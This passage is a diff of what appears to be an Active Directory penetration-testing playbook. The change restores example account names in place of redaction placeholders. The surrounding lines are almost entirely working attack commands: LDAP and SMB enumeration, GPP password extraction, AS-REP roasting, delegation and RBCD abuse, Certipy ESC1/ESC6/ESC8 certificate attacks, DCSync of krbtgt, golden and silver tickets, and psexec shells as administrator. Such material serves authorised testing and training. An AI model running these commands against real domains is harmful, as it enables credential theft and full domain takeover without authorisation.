@@ -34,7 +34,7 @@ netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local --groups
 netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' -d corp.local --users
 
 # LDAP enumeration — domain controllers
-ldapsearch -x -H ldap://10.0.0.5 -D "<EMAIL-REDACTED>" -w "Password123" \
+ldapsearch -x -H ldap://10.0.0.5 -D "testuser@corp.local" -w "Password123" \
   -b "OU=Domain Controllers,DC=corp,DC=local" "(objectClass=computer)" dNSHostName
 
 # Enumerate trust relationships
@@ -47,12 +47,12 @@ netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --pass-pol
 netexec smb 10.0.0.5 -u 'testuser' -p 'Password123' --gpp-passwords
 
 # Find computers with unconstrained delegation
-ldapsearch -x -H ldap://10.0.0.5 -D "<EMAIL-REDACTED>" -w "Password123" \
+ldapsearch -x -H ldap://10.0.0.5 -D "testuser@corp.local" -w "Password123" \
   -b "DC=corp,DC=local" "(&(objectCategory=computer)(userAccountControl:1.2.840.113556.1.4.803:=524288))" \
   dNSHostName
 
 # Find users with constrained delegation
-ldapsearch -x -H ldap://10.0.0.5 -D "<EMAIL-REDACTED>" -w "Password123" \
+ldapsearch -x -H ldap://10.0.0.5 -D "testuser@corp.local" -w "Password123" \
   -b "DC=corp,DC=local" "(&(objectCategory=user)(msds-allowedtodelegateto=*))" \
   sAMAccountName msds-allowedtodelegateto
 
@@ -94,7 +94,7 @@ impacket-GetNPUsers 'corp.local/' -usersfile domain_users.txt \
   -dc-ip 10.0.0.5 -format hashcat
 
 # Find managed service accounts
-ldapsearch -x -H ldap://10.0.0.5 -D "<EMAIL-REDACTED>" -w "Password123" \
+ldapsearch -x -H ldap://10.0.0.5 -D "testuser@corp.local" -w "Password123" \
   -b "DC=corp,DC=local" "(objectClass=msDS-GroupManagedServiceAccount)" \
   sAMAccountName msDS-GroupMSAMembership
 ```
@@ -141,7 +141,7 @@ hashcat -m 18200 asrep.txt /usr/share/wordlists/rockyou.txt
 impacket-getST 'corp.local/svc_web:WebPass123' -spn 'CIFS/fileserver.corp.local' \
   -dc-ip 10.0.0.5 -impersonate administrator
 export KRB5CCNAME=administrator.ccache
-impacket-psexec 'corp.local/<EMAIL-REDACTED>' -k -no-pass
+impacket-psexec 'corp.local/administrator@fileserver.corp.local' -k -no-pass
 
 # Resource-Based Constrained Delegation (RBCD)
 impacket-addcomputer 'corp.local/testuser:Password123' -computer-name 'EVIL$' \
@@ -156,13 +156,13 @@ impacket-getST 'corp.local/EVIL$:EvilPass123' -spn 'CIFS/target.corp.local' \
 
 ```bash
 # Enumerate ADCS with Certipy
-certipy find -u '<EMAIL-REDACTED>' -p 'Password123' -dc-ip 10.0.0.5 \
+certipy find -u 'testuser@corp.local' -p 'Password123' -dc-ip 10.0.0.5 \
   -vulnerable -stdout
 
 # ESC1 — Vulnerable certificate template (enrollee can specify SAN)
-certipy req -u '<EMAIL-REDACTED>' -p 'Password123' \
+certipy req -u 'testuser@corp.local' -p 'Password123' \
   -target ca.corp.local -ca CORP-CA \
-  -template VulnerableWebServer -upn <EMAIL-REDACTED>
+  -template VulnerableWebServer -upn administrator@corp.local
 
 # Authenticate with the certificate
 certipy auth -pfx administrator.pfx -dc-ip 10.0.0.5
@@ -171,9 +171,9 @@ certipy auth -pfx administrator.pfx -dc-ip 10.0.0.5
 # Modify template to enable ESC1 conditions, then exploit as above
 
 # ESC6 — EDITF_ATTRIBUTESUBJECTALTNAME2 flag on CA
-certipy req -u '<EMAIL-REDACTED>' -p 'Password123' \
+certipy req -u 'testuser@corp.local' -p 'Password123' \
   -target ca.corp.local -ca CORP-CA \
-  -template User -upn <EMAIL-REDACTED>
+  -template User -upn administrator@corp.local
 
 # ESC8 — NTLM relay to HTTP enrollment endpoint
 certipy relay -target 'http://ca.corp.local/certsrv/certfnsh.asp' \
@@ -203,7 +203,7 @@ mimikatz# lsadump::dcsync /domain:corp.local /user:krbtgt
 impacket-ticketer -nthash <krbtgt_nthash> -domain-sid S-1-5-21-... \
   -domain corp.local administrator
 export KRB5CCNAME=administrator.ccache
-impacket-psexec 'corp.local/<EMAIL-REDACTED>' -k -no-pass
+impacket-psexec 'corp.local/administrator@dc01.corp.local' -k -no-pass
 
 # With Mimikatz
 mimikatz# kerberos::golden /user:administrator /domain:corp.local \
@@ -218,7 +218,7 @@ impacket-ticketer -nthash <service_nthash> -domain-sid S-1-5-21-... \
   -domain corp.local -spn MSSQL/sqlserver.corp.local administrator
 
 export KRB5CCNAME=administrator.ccache
-impacket-mssqlclient 'corp.local/<EMAIL-REDACTED>' -k -no-pass
+impacket-mssqlclient 'corp.local/administrator@sqlserver.corp.local' -k -no-pass
 ```
 
 ## Phase 5 — Persistence Demonstration
